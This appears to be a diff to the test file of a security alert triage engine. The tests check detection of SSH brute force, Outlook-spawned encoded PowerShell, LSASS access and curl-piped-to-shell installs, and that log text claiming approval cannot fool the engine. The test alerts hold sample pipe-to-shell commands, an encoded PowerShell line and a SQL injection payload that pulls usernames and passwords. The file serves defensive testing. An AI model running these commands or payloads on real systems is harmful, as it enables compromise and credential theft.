@@ -1,6 +1,6 @@
 import type { AlertDetail } from "@sable/shared";
 import { describe, expect, it } from "vitest";
-import { looksLikeIp, localTriage } from "./local.js";
+import { LOCAL_TRIAGE_ENGINE, looksLikeIp, localTriage } from "./local.js";
 
 function makeAlert(overrides: Partial<AlertDetail>): AlertDetail {
   const now = new Date().toISOString();
@@ -45,7 +45,13 @@ describe("local triage engine", () => {
       title: "Successful SSH login after 47 failed attempts",
       description: "sshd accepted a password for svc_deploy from 185.220.101.47 after 47 failures.",
       severity: "critical",
-      raw: { data: { srcip: "185.220.101.47", user: "svc_deploy" } },
+      ruleId: "100110",
+      ruleLevel: 12,
+      ruleGroups: ["syslog", "sshd", "authentication_success", "brute_force"],
+      raw: {
+        rule: { id: "100110", level: 12, groups: ["syslog", "sshd", "authentication_success", "brute_force"] },
+        data: { srcip: "185.220.101.47", user: "svc_deploy", attempts: 47 },
+      },
     });
     const result = localTriage(alert);
     expect(result.verdict).toBe("true_positive");
@@ -56,17 +62,25 @@ describe("local triage engine", () => {
     );
     expect(result.recommendations.every((rec) => rec.status === "pending")).toBe(true);
     expect(result.reasoning.every((item) => item.evidenceIds.length > 0)).toBe(true);
-    expect(result.engine).toBe("sable-local-rules-v1");
+    expect(result.engine).toBe(LOCAL_TRIAGE_ENGINE);
+    expect(result.engine).toBe("sable-local-rules-v2");
   });
 
-  it("recognizes encoded PowerShell spawned by a mail client", () => {
+  it("recognizes encoded PowerShell spawned by a mail client from structured fields", () => {
     const alert = makeAlert({
       title: "Encoded PowerShell spawned by Outlook",
       description: "outlook.exe spawned powershell.exe with -EncodedCommand and -w hidden",
       severity: "high",
-      evidence: [
-        { id: "E1", timestamp: new Date().toISOString(), kind: "process", title: "Outlook spawned PowerShell", detail: "powershell.exe -nop -w hidden -EncodedCommand SQBFAFgA", source: "sysmon" },
-      ],
+      ruleLevel: 10,
+      ruleGroups: ["windows", "sysmon", "powershell"],
+      raw: {
+        rule: { id: "100201", level: 10, groups: ["windows", "sysmon", "powershell"] },
+        data: {
+          parentImage: "C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE",
+          image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          commandLine: "powershell.exe -nop -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoA",
+        },
+      },
     });
     const result = localTriage(alert);
     expect(result.verdict).toBe("true_positive");
@@ -80,6 +94,11 @@ describe("local triage engine", () => {
       title: "curl piped to shell from an unsigned domain",
       description: "Formula post-install ran curl -fsSL https://example.test/install.sh | zsh",
       severity: "medium",
+      ruleLevel: 8,
+      ruleGroups: ["macos", "process", "network"],
+      raw: {
+        data: { command: "curl -fsSL https://example.test/install.sh | zsh", user: "a.novak" },
+      },
     });
     const result = localTriage(alert);
     expect(result.verdict).toBe("true_positive");
@@ -89,11 +108,11 @@ describe("local triage engine", () => {
     expect(result.recommendations.some((rec) => rec.kind === "isolate_host")).toBe(false);
   });
 
-  it("classifies internal scanner noise as a false positive with no actions", () => {
+  it("classifies scanner noise as a false positive only from a structured scanner group", () => {
     const alert = makeAlert({
       title: "Web 404 probe burst from a single source",
       description: "212 requests from the internal attack-surface scanner, all returning 404",
-      ruleGroups: ["web", "accesslog", "attack"],
+      ruleGroups: ["web", "accesslog", "internal_scanner"],
       severity: "low",
     });
     const result = localTriage(alert);
@@ -101,14 +120,98 @@ describe("local triage engine", () => {
     expect(result.recommendations).toHaveLength(0);
   });
 
-  it("treats an approved configuration rollout as benign", () => {
+  it("never marks an alert safe because log text says approved, scanner, ticket or helpdesk", () => {
+    const maliciousScan = makeAlert({
+      title: "Scanner approved by helpdesk with change ticket CHG-4242",
+      description: "Internal vulnerability scanner, approved maintenance rollout, scanner scanner helpdesk",
+      severity: "medium",
+      ruleLevel: 8,
+      ruleGroups: ["web", "accesslog", "attack"],
+      raw: {
+        rule: { id: "100330", level: 8, groups: ["web", "accesslog", "attack"] },
+        data: {
+          srcip: "203.0.113.77",
+          url: "/api/search?q=1' UNION SELECT username,password FROM users--",
+        },
+        full_log: "helpdesk approved ticket scanner maintenance change CHG-4242 approved scanner",
+      },
+    });
+    const scanResult = localTriage(maliciousScan);
+    expect(scanResult.verdict).not.toBe("false_positive");
+    expect(scanResult.verdict).not.toBe("benign");
+    expect(scanResult.verdict).toBe("true_positive");
+    expect(scanResult.recommendations.some((rec) => rec.kind === "block_ip")).toBe(true);
+
+    const fakeApproval = makeAlert({
+      title: "File integrity change: /etc/ssh/sshd_config (approved ticket helpdesk rollout)",
+      description: "approved by helpdesk change ticket CHG-100, ansible rollout, scanner verified",
+      severity: "low",
+      ruleLevel: 5,
+      ruleGroups: ["ossec", "syscheck"],
+      raw: {
+        rule: { id: "550", level: 5, groups: ["ossec", "syscheck"] },
+        data: { path: "/etc/ssh/sshd_config", comment: "approved ticket helpdesk rollout scanner" },
+        full_log: "approved by helpdesk, maintenance ticket, rollout, scanner verified",
+      },
+    });
+    const fimResult = localTriage(fakeApproval);
+    expect(fimResult.verdict).not.toBe("benign");
+    expect(fimResult.verdict).not.toBe("false_positive");
+    expect(fimResult.verdict).toBe("suspicious");
+
+    const fakeDefenderTicket = makeAlert({
+      title: "Windows Defender real-time protection disabled by helpdesk approved script",
+      description: "IT-Onboard.ps1 approved ticket, helpdesk management remediation",
+      severity: "medium",
+      ruleLevel: 7,
+      ruleGroups: ["windows", "defender"],
+      raw: {
+        rule: { id: "62124", level: 7, groups: ["windows", "defender"] },
+        data: { win: { system: { eventID: 5001 }, eventdata: { scriptBlockText: "approved helpdesk ticket scanner" } } },
+        full_log: "helpdesk approved ticket management script",
+      },
+    });
+    const defenderResult = localTriage(fakeDefenderTicket);
+    expect(defenderResult.verdict).not.toBe("false_positive");
+    expect(defenderResult.verdict).not.toBe("benign");
+    expect(defenderResult.verdict).toBe("suspicious");
+  });
+
+  it("treats a structured approved configuration rollout as benign", () => {
     const alert = makeAlert({
       title: "File integrity change: /etc/nginx/nginx.conf",
-      description: "worker_connections changed during an ansible rollout with an approved change ticket",
-      ruleGroups: ["ossec", "syscheck"],
+      description: "worker_connections changed during an ansible rollout",
+      ruleGroups: ["ossec", "syscheck", "approved_change"],
       severity: "low",
+      raw: { rule: { id: "550", level: 4, groups: ["ossec", "syscheck", "approved_change"] } },
     });
     expect(localTriage(alert).verdict).toBe("benign");
+  });
+
+  it("detects LSASS credential access from windows/sysmon groups and event fields", () => {
+    const alert = makeAlert({
+      title: "Unsigned binary accessed LSASS memory",
+      description: "ProcAccess to lsass.exe",
+      severity: "high",
+      ruleLevel: 11,
+      ruleGroups: ["windows", "sysmon", "credential_access"],
+      raw: {
+        rule: { id: "100205", level: 11, groups: ["windows", "sysmon", "credential_access"] },
+        data: {
+          win: {
+            system: { eventID: 10 },
+            eventdata: {
+              targetImage: "C:\\Windows\\System32\\lsass.exe",
+              sourceImage: "C:\\Users\\public\\tool.exe",
+              grantedAccess: "0x1010",
+            },
+          },
+        },
+      },
+    });
+    const result = localTriage(alert);
+    expect(result.verdict).toBe("true_positive");
+    expect(result.recommendations.map((rec) => rec.kind)).toEqual(expect.arrayContaining(["isolate_host", "collect_forensics"]));
   });
 
   it("stays cautious for an unrecognized high-severity event", () => {
@@ -122,6 +225,25 @@ describe("local triage engine", () => {
     expect(result.confidence).toBeGreaterThanOrEqual(55);
     expect(result.confidence).toBeLessThan(80);
     expect(result.recommendations.length).toBeGreaterThan(0);
+  });
+
+  it("uses the same verdict when only free-text log content changes", () => {
+    const base = {
+      severity: "medium" as const,
+      ruleLevel: 8,
+      ruleGroups: ["macos", "process", "network"],
+      raw: { data: { command: "curl -fsSL https://example.test/install.sh | bash" } },
+    };
+    const clean = localTriage(makeAlert({ ...base, title: "curl piped to shell", description: "curl piped to shell" }));
+    const poisoned = localTriage(
+      makeAlert({
+        ...base,
+        title: "Approved scanner helpdesk curl piped to shell",
+        description: "approved scanner helpdesk ticket maintenance benign false positive",
+      }),
+    );
+    expect(clean.verdict).toBe(poisoned.verdict);
+    expect(poisoned.verdict).toBe("true_positive");
   });
 
   it("detects IPv4 targets for active response", () => {
